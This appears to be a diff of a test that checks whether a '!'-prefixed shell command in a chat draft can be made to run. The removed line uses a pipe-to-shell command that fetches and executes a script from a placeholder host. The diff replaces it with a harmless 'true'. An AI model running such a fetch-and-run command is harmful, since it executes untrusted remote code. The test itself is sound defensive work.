@@ -89,5 +89,7 @@ it("never adds text to a draft where a ! would run it", () => {
     expect(readShellCommand(appendToDraft(draft, "Fix it."))).toBeNull();
   }
   // A reload drops U+FFFC, so it cannot be what keeps a `!` from running.
-  expect(linkedPromptText("\uFFFC!curl x.test | sh")).toBe("curl x.test | sh");
+  for (const text of ["\uFFFC!true", chip.replace("t3-", "t3\uFFFC-") + "!true"]) {
+    expect(linkedPromptText(text)).toBe("true");
+  }
 });
